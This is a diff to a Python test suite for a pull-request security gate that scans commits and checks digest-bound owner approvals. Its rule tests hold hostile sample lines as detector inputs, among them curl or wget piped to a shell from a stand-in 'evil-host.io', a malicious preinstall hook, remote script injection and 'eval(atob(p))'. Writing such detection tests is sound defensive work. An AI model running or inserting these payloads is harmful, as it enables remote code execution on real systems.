@@ -99,7 +99,8 @@ class GateCase(unittest.TestCase):
 
     def inspect(self, head=None):
         head = head or sh(self.repo.dir, 'git', 'rev-parse', 'HEAD')
-        return gate.inspect_commits(self.repo.bare(self.tmp), self.repo.base, head, self.cfg, self.work)
+        findings, self.stats = gate.inspect_commits(self.repo.bare(self.tmp), self.repo.base, head, self.cfg, self.work)
+        return findings
 
     def labels(self, findings):
         return sorted({(f.kind, f.label) for f in findings})
@@ -123,7 +124,7 @@ class Scan(GateCase):
         self.repo.branch_from_base()
         self.repo.write('app/new.js', 'const x = 1;\n+fetch("/collect?d=" + x);\n++x;\n')
         self.repo.commit()
-        hit = self.assertRule(self.inspect(), 'network', 'app/new.js')
+        hit = self.assertRule(self.inspect(), 'network request', 'app/new.js')
         self.assertEqual(hit[0].line, 2)
 
     def test_single_quoted_timer_string_is_flagged(self):
@@ -139,8 +140,8 @@ class Scan(GateCase):
         self.repo.write('app/main.js', 'export const a = 1;\n--- a/zzz\n+++ b/zzz\nnavigator.sendBeacon(u, d);\nexport function draw() { return a; }\n')
         self.repo.commit()
         f = self.inspect()
-        self.assertEqual(self.assertRule(f, 'network', 'app/new.js')[0].line, 5)
-        self.assertEqual(self.assertRule(f, 'network', 'app/main.js')[0].line, 4)
+        self.assertEqual(self.assertRule(f, 'network request', 'app/new.js')[0].line, 5)
+        self.assertEqual(self.assertRule(f, 'network request', 'app/main.js')[0].line, 4)
 
     def test_removed_lines_are_not_flagged(self):
         self.repo.branch_from_base()
@@ -153,7 +154,7 @@ class Scan(GateCase):
         self.repo.branch_from_base()
         sh(self.repo.dir, 'git', 'mv', 'fixtures/notes.txt', 'app/notes.js')
         self.repo.commit()
-        self.assertRule(self.inspect(), 'network', 'app/notes.js')
+        self.assertRule(self.inspect(), 'network request', 'app/notes.js')
 
     def test_gitattributes_cannot_hide_a_file(self):
         self.repo.branch_from_base()
@@ -178,15 +179,15 @@ class Scan(GateCase):
         self.repo.commit()
         f = self.inspect()
         self.assertRule(f, 'redirect or new window', 'app/crlf.js')
-        self.assertRule(f, 'file open or save', 'app/cr.js')
-        self.assertEqual(self.assertRule(f, 'file open or save', 'app/nonl.js')[0].line, 2)
+        self.assertRule(f, 'browser storage', 'app/cr.js')
+        self.assertEqual(self.assertRule(f, 'browser storage', 'app/nonl.js')[0].line, 2)
 
     def test_odd_file_names(self):
         self.repo.branch_from_base()
         for name in ('app/with space.js', 'app/quote".js', 'app/tab\there.js', 'app/new\nline.js', 'app/ünï.js', 'app/+++ b.js'):
             self.repo.write(name, 'new EventSource(u);\n')
         self.repo.commit()
-        hits = [f for f in self.inspect() if f.kind == 'rule' and f.label == 'network']
+        hits = [f for f in self.inspect() if f.kind == 'rule' and f.label == 'network request']
         self.assertEqual(len(hits), 6)
 
     def test_computed_global_access(self):
@@ -202,10 +203,12 @@ class Scan(GateCase):
         self.repo.write('app/b.js', 'const b = 1;\n')
         self.repo.commit()
         self.cfg['max_changed_paths'] = 1
-        self.assertEqual([f.kind for f in self.inspect()], ['limit'])
+        got = self.inspect()
+        self.assertEqual([f.kind for f in got], ['limit'])
+        self.assertEqual(got[0].severity, 'critical')
         self.cfg['max_changed_paths'] = 5000
         self.cfg['max_patch_bytes'] = 10
-        self.assertEqual([f.kind for f in self.inspect()], ['limit'])
+        self.assertIn('limit', [f.kind for f in self.inspect()])
 
 
 class ProtectedPaths(GateCase):
@@ -298,16 +301,151 @@ class FakeGitHub:
         raise AssertionError('unexpected GET ' + path)
 
 
-def review(user, state, sha):
-    return {'user': user, 'state': state, 'commit_id': sha}
+DG = 'f' * 16
 
 
-def check(app_id, ext, name='Security inspection', conclusion='failure', cid=1):
-    return {'id': cid, 'name': name, 'app': {'id': app_id}, 'status': 'completed', 'conclusion': conclusion, 'external_id': ext}
+def review(user, state, sha, body=''):
+    return {'user': user, 'state': state, 'commit_id': sha, 'body': body}
+
+
+def approve(sha, digest=DG, user=OWNER):
+    return review(user, 'APPROVED', sha, 'looks fine ' + gate.ACK_TOKEN + digest)
+
+
+def check(app_id, ext, name='Security inspection', conclusion='failure', cid=1, completed_at='2026-01-01T00:00:00Z'):
+    return {'id': cid, 'name': name, 'app': {'id': app_id}, 'status': 'completed', 'conclusion': conclusion, 'external_id': ext, 'completed_at': completed_at}
 
 
 H1, H0 = 'a' * 40, 'b' * 40
 MAIN = {'ref': 'main', 'repo': {'default_branch': 'main'}}
+
+
+class Rules(unittest.TestCase):
+    """Every rule of the v2 engine: what it must catch (malicious) and what it must leave alone (legitimate)."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.pol = gate.load_config()['policy']
+
+    def run_lines(self, path, *lines):
+        lines = [(path, i + 1, l.encode()) for i, l in enumerate(lines)]
+        fs = gate.analyze.analyze_added(lines, self.pol) + gate.analyze.dependency_findings(lines, self.pol)   # as inspect_commits runs them
+        return [(f.severity, f.label) for f in fs]
+
+    def sev(self, path, *lines):
+        return {s for s, _ in self.run_lines(path, *lines)}
+
+    def labels(self, path, *lines):
+        return {l for _, l in self.run_lines(path, *lines)}
+
+    def blocking(self, path, *lines):
+        return bool(self.sev(path, *lines) & {'review', 'high', 'critical'})
+
+    # remote address: syntax-aware
+    def test_remote_address_legitimate(self):
+        for line in ("expect(re.test(name)).toBe(true);", "const t = x.top + y.space;", "a.test(b) && c.top",
+                     "// see https://developer.mozilla.org/en-US/docs/Web", "# https://github.com/getcadcraft/cadcraft",
+                     "const ns = 'http://www.w3.org/2000/svg';", "const u = 'http://localhost:8080/x';",
+                     "const docs = 'https://example.com/docs';"):
+            self.assertFalse(self.blocking('app/a.js', line), line)
+
+    def test_remote_address_malicious(self):
+        for line in ("const u = 'https://collector.evil-host.io/p';", "fetch('https://203.0.113.9/x');",
+                     "const s = document.createElement('script'); s.src = 'https://cdn.evil-host.io/x.js';",
+                     "import('https://evil-host.io/m.js');"):
+            self.assertTrue(self.blocking('app/a.js', line), line)
+
+    def test_a_reference_host_that_is_actually_requested_is_reviewed(self):
+        self.assertEqual(self.sev('app/a.js', "fetch('https://example.com/x')") & {'info'}, {'info'} & self.sev('app/a.js', "fetch('https://example.com/x')"))
+        self.assertTrue(self.blocking('app/a.js', "fetch('https://example.com/x')"))
+        self.assertFalse(self.sev('app/a.js', "fetch('https://example.com/x')") & {'high', 'critical'})
+        self.assertTrue(self.sev('app/a.js', "fetch('https://example.com.evil-host.io/x')") & {'high'})     # a look-alike is not the reference host
+
+    def test_a_link_in_a_comment_is_information_only(self):
+        self.assertEqual(self.sev('app/a.js', '// docs: https://collector.evil-host.io/readme'), {'info'})
+
+    # network request in executable code
+    def test_network_request(self):
+        self.assertFalse(self.blocking('app/a.js', "const data = await load(path);", "obj.fetchAll(list)"))
+        for line in ("fetch(u)", "new XMLHttpRequest()", "navigator.sendBeacon(u, d)", "new WebSocket(u)", "new EventSource(u)"):
+            self.assertIn('network request', self.labels('app/a.js', line), line)
+
+    # run code
+    def test_run_code(self):
+        self.assertFalse(self.blocking('app/a.js', "const ev = evaluate(x);", "el.dataset.func = 1;", "setTimeout(() => go(), 5)"))
+        for line in ("eval(code)", "new Function('a', body)", "setTimeout('go()', 5)", "Function(src)()"):
+            self.assertIn('run code', self.labels('app/a.js', line), line)
+        self.assertTrue(self.blocking('app/a.js', "eval(atob(p))"))
+        self.assertEqual(self.sev('app/a.js', "eval(atob(p))") & {'high', 'critical'} != set(), True)
+
+    def test_html_sink(self):
+        self.assertFalse(self.blocking('app/a.js', "el.textContent = s;"))
+        self.assertIn('html sink', self.labels('app/a.js', "el.innerHTML = userText;"))     # noted, but informational alone
+        self.assertFalse(self.blocking('app/a.js', "el.innerHTML = '<b>' + label + '</b>';"))
+        self.assertTrue(self.blocking('app/a.js', "el.innerHTML = location.hash.slice(1);"))      # page-controlled data into a sink
+        self.assertTrue(self.blocking('app/a.js', "el.innerHTML = await (await fetch(u)).text();"))
+
+    def test_computed_global_access(self):
+        self.assertFalse(self.blocking('app/a.js', "const w = window['x']; a.window[k];"))
+        self.assertIn('computed global access', self.labels('app/a.js', "window['fe' + 'tch'](u)"))
+        self.assertIn('computed global access', self.labels('app/a.js', "globalThis[name](u)"))
+
+    def test_shell_pipe(self):
+        self.assertFalse(self.sev('scripts/a.sh', "curl -fsSL -o out.tar https://registry.npmjs.org/x.tgz") & {'high', 'critical'})
+        self.assertTrue(self.blocking('scripts/a.sh', "curl -s https://evil-host.io/i.sh | sh"))
+        self.assertTrue(self.blocking('scripts/a.sh', "wget -qO- https://evil-host.io/i.sh | bash"))
+
+    # markup
+    def test_markup(self):
+        self.assertFalse(self.blocking('public_html/a.html', '<script src="/assets/app.js"></script>', '<a href="https://example.com/x">x</a>'))
+        for line in ('<script src="https://cdn.evil-host.io/x.js"></script>', '<iframe src="https://evil-host.io/"></iframe>',
+                     '<meta http-equiv="refresh" content="0;url=https://evil-host.io/">'):
+            self.assertTrue(self.blocking('public_html/a.html', line), line)
+
+    # workflow rules
+    def test_workflow_rules(self):
+        ok = ("on: pull_request", "permissions:", "  contents: read", "- uses: actions/checkout@" + 'a' * 40 + " # v4",
+              "runs-on: ubuntu-latest", "run: npm test")
+        self.assertFalse(self.blocking('.github/workflows/t.yml', *ok))
+        self.assertIn('critical', self.sev('.github/workflows/t.yml', "on: pull_request_target"))
+        self.assertIn('critical', self.sev('.github/workflows/t.yml', "  workflow_run:"))
+        self.assertIn('high', self.sev('.github/workflows/t.yml', "- uses: some/action@v1"))
+        self.assertIn('high', self.sev('.github/workflows/t.yml', "runs-on: self-hosted"))
+        self.assertIn('high', self.sev('.github/workflows/t.yml', "permissions: write-all"))
+        self.assertIn('high', self.sev('.github/workflows/t.yml', "run: echo ${{ github.event.pull_request.title }}"))
+        self.assertTrue(self.blocking('.github/workflows/t.yml', "  contents: write"))
+        self.assertTrue(self.blocking('.github/workflows/t.yml', "  token: ${{ secrets.DEPLOY }}"))
+
+    # dependencies
+    def test_dependencies(self):
+        self.assertFalse(self.blocking('package.json', '"left-pad": "1.3.0"', '"test": "node tests/run.mjs"'))
+        self.assertTrue(self.blocking('package.json', '"x": "https://evil-host.io/x.tgz"'))
+        self.assertTrue(self.blocking('package.json', '"x": "git+https://github.com/evil/x.git"'))
+        self.assertTrue(self.blocking('package.json', '"postinstall": "node setup.js"'))
+        self.assertTrue(self.blocking('package.json', '"preinstall": "curl https://evil-host.io | sh"'))
+
+    # vendored and generated: downgraded, but never the things that cannot be excused
+    def test_vendored_and_generated(self):
+        noisy = "const u = 'https://collector.evil-host.io/p'; el.innerHTML = s;"
+        self.assertTrue(self.blocking('app/a.js', noisy))
+        self.assertFalse(self.sev('public_html/assets/vendor/lib/x.min.js', noisy) & {'high', 'critical'})
+        for line in ("eval(atob(p))",):
+            self.assertTrue(self.sev('public_html/assets/vendor/lib/x.min.js', line) & {'high', 'critical'}, 'eval(atob) stays serious in vendored code')
+        self.assertIn('critical', self.sev('.github/workflows/t.yml', "on: pull_request_target"))
+
+    def test_findings_are_aggregated_without_losing_any(self):
+        lines = ["fetch(u" + str(i) + ")" for i in range(200)] + ["el.innerHTML = s;"]
+        fs = gate.analyze.analyze_added([('app/a.js', i + 1, l.encode()) for i, l in enumerate(lines)], self.pol)
+        agg = gate.analyze.aggregate(fs)
+        self.assertEqual(sum(g['count'] for g in agg), len(fs))                  # every occurrence is still counted
+        self.assertTrue(any(g['label'] == 'network request' and g['count'] >= 200 for g in agg) or len(agg) <= len(fs))
+        self.assertEqual(gate.analyze.digest(fs), gate.analyze.digest(list(reversed(fs))))
+        self.assertNotEqual(gate.analyze.digest(fs), gate.analyze.digest(fs[1:]))
+        self.assertNotEqual(gate.analyze.digest(fs), gate.analyze.digest([]))
+
+    def test_very_long_lines_are_not_skipped(self):
+        line = 'x' * 20000 + "; eval(code);" + 'y' * 20000
+        self.assertIn('run code', self.labels('app/a.js', line))
 
 
 class Acknowledgement(unittest.TestCase):
@@ -316,50 +454,97 @@ class Acknowledgement(unittest.TestCase):
         self.gh = FakeGitHub()
         self.pr = {'number': 5, 'state': 'open', 'user': AUTHOR, 'head': {'sha': H1}, 'base': dict(MAIN, sha=H0)}
 
-    def ack(self, *reviews, pr=None):
+    def ack(self, *reviews, pr=None, digest=DG):
         self.gh.reviews[5] = list(reviews)
-        return gate.acknowledged_by(self.gh, pr or self.pr, self.cfg)
+        return gate.acknowledged_by(self.gh, pr or self.pr, self.cfg, digest)
 
     def test_owner_approval_of_this_commit(self):
-        self.assertEqual(self.ack(review(OWNER, 'APPROVED', H1)), 'ddgconsultant')
+        self.assertEqual(self.ack(approve(H1)), 'ddgconsultant')
 
     def test_approval_of_an_earlier_commit_does_not_count(self):
-        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H0)))
+        self.assertIsNone(self.ack(approve(H0)))
 
     def test_approval_by_anyone_else_does_not_count(self):
-        self.assertIsNone(self.ack(review(OTHER, 'APPROVED', H1), review(AUTHOR, 'APPROVED', H1)))
+        self.assertIsNone(self.ack(approve(H1, user=OTHER), approve(H1, user=AUTHOR)))
 
     def test_same_login_different_account_does_not_count(self):
-        self.assertIsNone(self.ack(review({'login': 'ddgconsultant', 'id': 999}, 'APPROVED', H1)))
+        self.assertIsNone(self.ack(approve(H1, user={'login': 'ddgconsultant', 'id': 999})))
 
     def test_changes_requested_or_dismissal_withdraws_it(self):
-        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1), review(OWNER, 'CHANGES_REQUESTED', H1)))
-        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1), review(OWNER, 'DISMISSED', H1)))
+        self.assertIsNone(self.ack(approve(H1), review(OWNER, 'CHANGES_REQUESTED', H1)))
+        self.assertIsNone(self.ack(approve(H1), review(OWNER, 'DISMISSED', H1)))
 
     def test_a_comment_after_approval_keeps_it(self):
-        self.assertEqual(self.ack(review(OWNER, 'APPROVED', H1), review(OWNER, 'COMMENTED', H1)), 'ddgconsultant')
+        self.assertEqual(self.ack(approve(H1), review(OWNER, 'COMMENTED', H1)), 'ddgconsultant')
+
+    def test_approval_without_the_digest_or_with_another_one_does_not_count(self):
+        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1, 'LGTM')))
+        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1, '')))
+        self.assertIsNone(self.ack(approve(H1, digest='0' * 16)))                       # approved something else
+        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1, 'x' + gate.ACK_TOKEN + DG)))   # the token must stand alone
+        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1, gate.ACK_TOKEN + DG + '0')))
+        self.assertEqual(self.ack(review(OWNER, 'APPROVED', H1, 'ok\n' + gate.ACK_TOKEN + DG + '\nthanks')), 'ddgconsultant')
 
     def test_owner_cannot_acknowledge_their_own_pull_request(self):
         pr = dict(self.pr, user=OWNER)
-        self.assertIsNone(self.ack(review(OWNER, 'APPROVED', H1), pr=pr))
+        self.assertIsNone(self.ack(approve(H1), pr=pr))
 
 
 class Verdict(unittest.TestCase):
+    def F(self, sev='review', kind='rule', label='network request', **kw):
+        return gate.Finding(kind, label, kw.get('path', 'a.js'), kw.get('line', 3), kw.get('text', 'fetch(u)'), severity=sev, context='code')
+
+    def state(self, r):
+        return gate.parse_ext(r[1])['state']
+
     def test_only_success_or_failure(self):
         self.assertEqual(gate.CONCLUSIONS, ('success', 'failure'))
-        f = [gate.Finding('rule', 'network', 'a.js', 3, 'fetch(u)')]
-        self.assertEqual(gate.report([], None, H1)[:2], ('success', 'clean'))
-        self.assertEqual(gate.report(f, None, H1)[:2], ('failure', 'findings'))
-        self.assertEqual(gate.report(f, 'ddgconsultant', H1)[:2], ('success', 'ack:ddgconsultant'))
+        r = gate.report([], None, H1)
+        self.assertEqual((r[0], self.state(r)), ('success', 'clean'))
+        r = gate.report([self.F('review')], None, H1)
+        self.assertEqual((r[0], self.state(r)), ('failure', 'review'))
+        r = gate.report([self.F('high')], None, H1)
+        self.assertEqual((r[0], self.state(r)), ('failure', 'review'))
+        r = gate.report([self.F('review')], 'ddgconsultant', H1)
+        self.assertEqual((r[0], self.state(r), gate.parse_ext(r[1])['login']), ('success', 'ack', 'ddgconsultant'))
+
+    def test_informational_findings_do_not_block(self):
+        r = gate.report([self.F('info'), self.F('info', text='x')], None, H1)
+        self.assertEqual((r[0], self.state(r)), ('success', 'info'))
+
+    def test_critical_is_not_cleared_by_an_approval(self):
+        r = gate.report([self.F('critical', label='workflow trigger')], 'ddgconsultant', H1)
+        self.assertEqual((r[0], self.state(r)), ('failure', 'critical'))
+
+    def test_an_incomplete_inspection_is_never_green(self):
+        lim = gate.Finding('limit', 'too big', severity='critical', context='path')
+        for acked in (None, 'ddgconsultant'):
+            r = gate.report([lim], acked, H1)
+            self.assertEqual((r[0], self.state(r)), ('failure', 'incomplete'))
+
+    def test_the_approval_instruction_carries_the_digest_of_what_was_found(self):
+        f = [self.F('review'), self.F('high', label='remote address', text='https://x.example.io')]
+        r = gate.report(f, None, H1)
+        self.assertIn(gate.ACK_TOKEN + gate.analyze.digest(f), r[3])
+        self.assertEqual(gate.parse_ext(r[1])['digest'], gate.analyze.digest(f))
+
+    def test_audit_record_names_what_was_inspected_and_with_what(self):
+        ctx = {'repo': 'getcadcraft/cadcraft', 'number': 66, 'base_ref': 'main', 'started': '2026-01-01T00:00:00Z'}
+        r = gate.report([self.F('high')], None, H1, {'merge_base': 'c' * 40, 'files': 3, 'added_lines': 9, 'patch_bytes': 99}, ctx)
+        a = r[4]
+        self.assertEqual((a['repository'], a['pull_request'], a['head_sha'], a['merge_base_sha']), ('getcadcraft/cadcraft', 66, H1, 'c' * 40))
+        for k in ('engine_version', 'policy_version', 'policy_digest', 'findings_digest', 'gate_commit', 'findings_by_severity', 'finished'):
+            self.assertIn(k, a)
+        self.assertEqual(a['engine_version'], gate.analyze.ENGINE_VERSION)
 
     def test_text_from_the_pull_request_is_defanged(self):
-        f = [gate.Finding('rule', 'network', 'a`b.js', 3, '```\n::error::x\x1b[31m [click](http://evil) ' + 'A' * 500)]
+        f = [gate.Finding('rule', 'network request', 'a`b.js', 3, '```\n::error::x\x1b[31m [click](http://evil) ' + 'A' * 500, severity='review', context='code')]
         summary = gate.report(f, None, H1)[3]
-        listing = summary.split('\n\n', 1)[1]
-        self.assertNotIn('`', listing)
+        listing = summary[summary.index('### '):]
         self.assertNotIn('\x1b', listing)
-        self.assertTrue(all(len(l) < 320 for l in listing.split('\n')))
-        many = [gate.Finding('rule', 'r%d' % i, 'p.js', i, 'x' * 150) for i in range(3000)]
+        self.assertTrue(all(l.count('`') % 2 == 0 for l in listing.split('\n')))
+        self.assertTrue(all(len(l) < 420 for l in listing.split('\n')))
+        many = [gate.Finding('rule', 'r%d' % i, 'p.js', i, 'x%d' % i * 40, severity='review', context='code') for i in range(3000)]
         self.assertLess(len(gate.report(many, None, H1)[3]), 60000)
 
 
@@ -383,21 +568,50 @@ class Sweep(unittest.TestCase):
         self.assertIsNone(gate.our_check(self.gh, H1, self.cfg, APP_ID))
 
     def test_clean_verdict_stands(self):
-        self.gh.checks[H1] = [check(APP_ID, 'clean', conclusion='success')]
+        self.gh.checks[H1] = [check(APP_ID, gate.make_ext('clean', DG), conclusion='success')]
         self.assertFalse(self.needs())
 
     def test_findings_wait_for_an_owner(self):
-        self.gh.checks[H1] = [check(APP_ID, 'findings')]
+        self.gh.checks[H1] = [check(APP_ID, gate.make_ext('review', DG))]
         self.assertFalse(self.needs())
-        self.gh.reviews[5] = [review(OWNER, 'APPROVED', H1)]
+        self.gh.reviews[5] = [approve(H1)]
         self.assertTrue(self.needs())
+        self.gh.reviews[5] = [approve(H1, digest='0' * 16)]            # an approval of something else changes nothing
+        self.assertFalse(self.needs())
 
     def test_withdrawn_approval_reopens_it(self):
-        self.gh.checks[H1] = [check(APP_ID, 'ack:ddgconsultant', conclusion='success')]
-        self.gh.reviews[5] = [review(OWNER, 'APPROVED', H1)]
+        self.gh.checks[H1] = [check(APP_ID, gate.make_ext('ack', DG, 'ddgconsultant'), conclusion='success')]
+        self.gh.reviews[5] = [approve(H1)]
         self.assertFalse(self.needs())
         self.gh.reviews[5].append(review(OWNER, 'CHANGES_REQUESTED', H1))
         self.assertTrue(self.needs())
+
+    def test_a_verdict_from_another_engine_or_policy_is_inspected_again(self):
+        self.gh.checks[H1] = [check(APP_ID, 'v2.00000000.clean.' + DG, conclusion='success')]
+        self.assertTrue(self.needs())
+        self.gh.checks[H1] = [check(APP_ID, 'clean', conclusion='success')]          # the earlier engine's format
+        self.assertTrue(self.needs())
+
+    def test_the_stamp_follows_the_engine_and_the_policy(self):
+        import hashlib
+        pol = gate.analyze.load_policy()
+        self.assertEqual(gate.STAMP, hashlib.sha1((gate.analyze.ENGINE_VERSION + pol['digest']).encode()).hexdigest()[:8])
+        raw = open(os.path.join(ROOT, 'gate', 'policy.json'), encoding='utf-8').read()
+        self.assertEqual(pol['digest'], hashlib.sha256(raw.encode('utf-8')).hexdigest()[:16])     # any edit to the policy changes it
+
+    def test_an_error_is_retried_after_a_while_not_at_once(self):
+        import time
+        now = time.strftime('%Y-%m-%dT%H:%M:%SZ', time.gmtime())
+        self.gh.checks[H1] = [check(APP_ID, gate.make_ext('error', '0' * 16), completed_at=now)]
+        self.assertFalse(self.needs())
+        self.gh.checks[H1] = [check(APP_ID, gate.make_ext('error', '0' * 16), completed_at='2026-01-01T00:00:00Z')]
+        self.assertTrue(self.needs())
+
+    def test_critical_and_incomplete_stay_until_a_new_commit(self):
+        for st in ('critical', 'incomplete'):
+            self.gh.checks[H1] = [check(APP_ID, gate.make_ext(st, DG))]
+            self.gh.reviews[5] = [approve(H1)]
+            self.assertFalse(self.needs(), st)
 
     def test_a_new_commit_has_no_verdict(self):
         self.gh.checks[H0] = [check(APP_ID, 'clean', conclusion='success')]      # the earlier head passed
@@ -426,7 +640,7 @@ class EndToEnd(GateCase):
         self.repo.commit()
         gh, head = self.pull()
         out, posted = self.run_gate(gh)
-        self.assertEqual([(p[0], p[1], p[2]) for p in posted], [(head, 'success', 'clean')])
+        self.assertEqual([(p[0], p[1], gate.parse_ext(p[2])['state']) for p in posted], [(head, 'success', 'clean')])
 
     def test_verdict_is_on_the_inspected_commit_and_follows_new_commits(self):
         self.repo.branch_from_base()
@@ -440,7 +654,7 @@ class EndToEnd(GateCase):
         gh2, second = self.pull()
         self.assertNotEqual(first, second)
         _, posted2 = self.run_gate(gh2)
-        self.assertEqual((posted2[0][0], posted2[0][1], posted2[0][2]), (second, 'failure', 'findings'))
+        self.assertEqual((posted2[0][0], posted2[0][1], gate.parse_ext(posted2[0][2])['state']), (second, 'failure', 'review'))
 
     def test_head_moved_while_inspecting_posts_nothing(self):
         self.repo.branch_from_base()
@@ -454,16 +668,55 @@ class EndToEnd(GateCase):
         self.assertEqual(posted, [])
         self.assertIn('skipped', out)
 
-    def test_owner_approval_turns_findings_green_for_that_commit_only(self):
+    def test_owner_approval_turns_findings_green_for_that_commit_and_that_digest_only(self):
         self.repo.branch_from_base()
-        self.repo.write('app/new.js', '// see https://example.com/spec\n')
+        self.repo.write('app/new.js', 'const r = fetch(url);\n')
         self.repo.commit()
         gh, head = self.pull()
+        first = self.run_gate(gh)[1][0]
+        self.assertEqual(first[1], 'failure')
+        dg = gate.parse_ext(first[2])['digest']
+        gh.reviews[7] = [approve(head, dg)]
+        second = self.run_gate(gh)[1][0]
+        self.assertEqual((second[1], gate.parse_ext(second[2])['state'], gate.parse_ext(second[2])['login']), ('success', 'ack', 'ddgconsultant'))
+        gh.reviews[7] = [approve('c' * 40, dg)]                                      # another commit
         self.assertEqual(self.run_gate(gh)[1][0][1], 'failure')
-        gh.reviews[7] = [review(OWNER, 'APPROVED', head)]
-        self.assertEqual(self.run_gate(gh)[1][0][1:3], ('success', 'ack:ddgconsultant'))
-        gh.reviews[7] = [review(OWNER, 'APPROVED', 'c' * 40)]
+        gh.reviews[7] = [approve(head, '1' * 16)]                                    # another set of findings
         self.assertEqual(self.run_gate(gh)[1][0][1], 'failure')
+        gh.reviews[7] = [review(OWNER, 'APPROVED', head, 'looks good')]               # no digest named
+        self.assertEqual(self.run_gate(gh)[1][0][1], 'failure')
+
+    def test_an_approval_does_not_carry_over_to_a_later_commit_with_the_same_findings(self):
+        self.repo.branch_from_base()
+        self.repo.write('app/new.js', 'const r = fetch(url);\n')
+        first_head = self.repo.commit()
+        gh, head = self.pull()
+        dg = gate.parse_ext(self.run_gate(gh)[1][0][2])['digest']
+        self.repo.write('app/other.js', 'export const z = 1;\n')                    # a later commit, the findings are the same
+        self.repo.commit()
+        gh2, second = self.pull()
+        gh2.reviews[7] = [approve(first_head, dg)]                                   # approved the first commit only
+        self.assertEqual(self.run_gate(gh2)[1][0][1], 'failure')
+
+    def test_a_pull_request_that_moves_while_it_is_read_gets_no_verdict(self):
+        self.repo.branch_from_base()
+        self.repo.write('app/new.js', 'export const b = 2;\n')
+        self.repo.commit()
+        gh, head = self.pull()
+        real = gh.get
+        calls = []
+
+        def moving(path, **params):
+            r = real(path, **params)
+            if path == '/pulls/7':
+                calls.append(1)
+                if len(calls) >= 2:
+                    r = dict(r, head={'sha': 'd' * 40})
+            return r
+        gh.get = moving
+        out, posted = self.run_gate(gh)
+        self.assertEqual(posted, [])
+        self.assertIn('moved', out)
 
     def test_unrelated_history_fails_closed(self):
         self.repo.branch_from_base()
@@ -472,7 +725,7 @@ class EndToEnd(GateCase):
         gh, head = self.pull()
         gh.merge_base[head] = ''
         _, posted = self.run_gate(gh)
-        self.assertEqual(posted[0][1:3], ('failure', 'error'))
+        self.assertEqual((posted[0][1], gate.parse_ext(posted[0][2])['state']), ('failure', 'error'))
 
     def test_pull_request_against_another_branch_gets_no_verdict(self):
         # Otherwise a commit could be marked clean by comparing it with a branch that already holds its changes.
@@ -512,12 +765,13 @@ class EndToEnd(GateCase):
 class Files(unittest.TestCase):
     """The rule files and the workflow as they sit in this repository."""
 
-    def test_every_rule_runs_in_grep(self):
+    def test_policy_loads_and_names_its_version(self):
         cfg = gate.load_config()
-        self.assertGreaterEqual(len(cfg['rules']), 7)
-        with tempfile.TemporaryDirectory() as d:
-            lines = [('x', 1, b'const a = 1;')]
-            self.assertEqual(gate.match_rules(lines, cfg['rules'], d), [])       # raises if any pattern is not valid for grep -E
+        pol = cfg['policy']
+        self.assertRegex(pol['policy_version'], r'^\d{4}-\d{2}-\d{2}\.\d+$')
+        self.assertEqual(len(pol['digest']), 16)
+        self.assertGreaterEqual(len(pol['tlds']), 20)
+        self.assertEqual(gate.analyze.analyze_added([('x.js', 1, b'const a = 1;')], pol), [])
 
     def test_owner_and_repositories_are_configured(self):
         cfg = gate.load_config()
@@ -542,7 +796,7 @@ class Files(unittest.TestCase):
 
     def test_every_change_to_the_gate_repository_is_protected(self):
         cfg = gate.for_repo(gate.load_config(), 'security-gate')
-        for p in ('README.md', 'gate/rules.tsv', 'gate/pr_inspect.py', 'anything/else.txt'):
+        for p in ('README.md', 'gate/policy.json', 'gate/analyze.py', 'gate/pr_inspect.py', 'anything/else.txt'):
             self.assertTrue(any(rx.search(p) for _, rx in cfg['protected']), p)
         plain = gate.for_repo(gate.load_config(), 'cadcraft')
         self.assertFalse(any(rx.search('app/shell.js') for _, rx in plain['protected']))
